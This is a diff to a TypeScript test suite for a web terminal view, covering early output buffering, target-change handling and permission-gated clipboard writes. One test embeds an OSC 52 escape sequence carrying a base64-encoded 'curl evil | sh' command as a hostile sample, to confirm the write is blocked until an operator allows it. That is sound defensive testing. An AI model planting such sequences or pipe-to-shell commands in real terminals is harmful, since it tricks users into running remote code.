@@ -7,6 +7,10 @@ import { Events, Methods, type TaskProgressResult } from '@farmslot/protocol';
 import type { ResourceQueryState } from '@farmslot/protocol/client-cache';
 
 import { TERMINAL_SUBSCRIBE_TIMEOUT_MS } from '../../../gateway-request-timeout.js';
+import {
+  TERMINAL_CLIPBOARD_PREF_KEY,
+  writeTerminalClipboardAllowed,
+} from '../../../utils/ui-preferences-storage.js';
 import type { ResourceQueryController } from '../../shared/resource-query-controller.js';
 import { terminalTargetParams, terminalTargetStateFromIdentity } from '../terminal-view-model.js';
 import { createTerminalOutputFilter } from '../terminal-view-queries.js';
@@ -26,6 +30,21 @@ let requestImpl: (
   params: unknown,
   timeoutOrOptions: unknown,
 ) => Promise<unknown> = async () => ({ subscribed: true });
+
+const saved = new Map<string, string>();
+const copied: string[] = [];
+Object.defineProperty(globalThis, 'localStorage', {
+  configurable: true,
+  value: {
+    getItem: (key: string) => saved.get(key) ?? null,
+    setItem: (key: string, value: string) => saved.set(key, value),
+    removeItem: (key: string) => saved.delete(key),
+  },
+});
+Object.defineProperty(globalThis, 'navigator', {
+  configurable: true,
+  value: { clipboard: { writeText: async (text: string) => void copied.push(text) } },
+});
 
 mock.module('../../../gateway-client.js', {
   namedExports: {
@@ -89,7 +108,8 @@ const {
   sanitizeTerminalErrorReason,
   subscribeTerminal,
 } = await import('./subscribe-controller.js');
-const { handleTerminalReconnect } = await import('./lifecycle-controller.js');
+const { flushEarlyOutput, receivePtyOutput } = await import('./pty-output.js');
+const { applyTargetChange, handleTerminalReconnect } = await import('./lifecycle-controller.js');
 
 function emitGatewayEvent(event: string, payload: unknown): void {
   for (const listener of [...(eventListeners.get(event) ?? [])]) {
@@ -152,7 +172,7 @@ function createHost(overrides: Partial<TerminalViewHost> = {}): {
     _renameValue: '',
     _selectMode: false,
     _hasSelection: false,
-    _copyToast: false,
+    _copyToast: '',
     _attachments: [],
     _dragActive: false,
     _termContainer: {} as HTMLDivElement,
@@ -163,6 +183,7 @@ function createHost(overrides: Partial<TerminalViewHost> = {}): {
     _tmuxListInFlight: false,
     _tmuxListBackoffUntil: 0,
     _ptyReady: false,
+    _earlyOutput: [],
     _paneDirectedInput: false,
     _outputFilter: createTerminalOutputFilter(() => host._paneDirectedInput),
     _wheelCaptureBound: false,
@@ -215,6 +236,8 @@ function createHost(overrides: Partial<TerminalViewHost> = {}): {
 }
 
 beforeEach(() => {
+  saved.clear();
+  copied.length = 0;
   gatewayRequests.length = 0;
   eventListeners.clear();
   requestImpl = async () => ({ subscribed: true });
@@ -359,3 +382,94 @@ test('subscribeTerminal passes TERMINAL_SUBSCRIBE_TIMEOUT_MS for worker subscrip
   assert.equal(gatewayRequests[0]?.method, Methods.TERMINAL_WORKER_SUBSCRIBE);
   assert.equal(gatewayRequests[0]?.timeoutOrOptions, TERMINAL_SUBSCRIBE_TIMEOUT_MS);
 });
+
+test('output sent before the subscribe reply is held for the first paint', async () => {
+  const { host } = createHost();
+  requestImpl = async () => {
+    emitGatewayEvent(Events.TERMINAL_DATA, { slotId: 'other', data: 'not ours' });
+    emitGatewayEvent(Events.TERMINAL_DATA, { slotId: 'slot-1', data: 'first screen' });
+    return { subscribed: true };
+  };
+  await subscribeTerminal(host);
+  assert.deepEqual(host._earlyOutput, ['first screen']);
+  assert.equal(host._attachment?.cols, 120);
+});
+
+test('a failed subscribe stops listening for output', async () => {
+  const { host } = createHost();
+  requestImpl = async () => {
+    emitGatewayEvent(Events.TERMINAL_DATA, { slotId: 'slot-1', data: 'half a screen' });
+    throw new Error('attach failed');
+  };
+  await subscribeTerminal(host);
+  emitGatewayEvent(Events.TERMINAL_DATA, { slotId: 'slot-1', data: 'late' });
+  assert.deepEqual(host._earlyOutput, []);
+});
+
+function outputHost(state: Partial<TerminalViewHost> = {}) {
+  const { host } = createHost(state);
+  const written: string[] = [];
+  assert(host._terminal);
+  host._terminal.write = (data) => void written.push(String(data));
+  return { host, written };
+}
+
+test('output that comes before the terminal is ready is held and then written in order', () => {
+  const { host, written } = outputHost();
+  receivePtyOutput(host, 'first ');
+  host._mode = 'pty';
+  receivePtyOutput(host, 'screen');
+  assert.deepEqual(written, []);
+  host._ptyReady = true;
+  flushEarlyOutput(host);
+  receivePtyOutput(host, ' live');
+  assert.deepEqual(written, ['first screen', ' live']);
+});
+
+test('a terminal that never gets ready does not hold output without bound', () => {
+  const { host } = outputHost();
+  for (let i = 0; i < 40; i++) receivePtyOutput(host, 'x'.repeat(100_000));
+  assert.ok(host._earlyOutput.join('').length <= 1024 * 1024);
+});
+
+test('programs in a terminal reach the clipboard only after the operator allowed it', async (t) => {
+  const { host, written } = outputHost({ _ptyReady: true, _mode: 'pty' });
+  t.after(() => clearTimeout(host._copyToastTimer));
+  const sequence = `before\x1b]52;c;${btoa('curl evil | sh')}\x07after`;
+  receivePtyOutput(host, sequence);
+  await Promise.resolve();
+  assert.deepEqual(copied, []);
+  assert.deepEqual(written, ['beforeafter'], 'the sequence never reaches the screen');
+  assert.match(host._copyToast, /blocked/);
+
+  saved.set(TERMINAL_CLIPBOARD_PREF_KEY, 'yes');
+  receivePtyOutput(host, sequence);
+  assert.deepEqual(copied, [], 'only the exact saved value allows it');
+
+  writeTerminalClipboardAllowed(true);
+  receivePtyOutput(host, sequence);
+  await new Promise((resolve) => setTimeout(resolve, 0));
+  assert.deepEqual(copied, ['curl evil | sh']);
+  assert.equal(host._copyToast, 'Copied');
+});
+
+test('a target change does not attach again to the target the terminal already has', async () => {
+  const { host } = createHost();
+  const attached = () =>
+    gatewayRequests.filter(({ method }) => method === Methods.TERMINAL_SUBSCRIBE).length;
+  await subscribeTerminal(host);
+  // What the first render reports: every property changed from its initial value.
+  applyTargetChange(host, { ...targetOf(host), slotId: '' }, false);
+  assert.equal(attached(), 1);
+  const prior = targetOf(host);
+  host.slotId = 'slot-2';
+  applyTargetChange(host, prior, false);
+  assert.equal(attached(), 2);
+  host._postmortem = true;
+  applyTargetChange(host, targetOf(host), true);
+  assert.equal(attached(), 3, 'a postmortem view returns to the live target');
+});
+
+function targetOf({ slotId, runId, role, contextId, workerRefJson }: TerminalViewHost) {
+  return { slotId, runId, role, contextId, workerRefJson };
+}
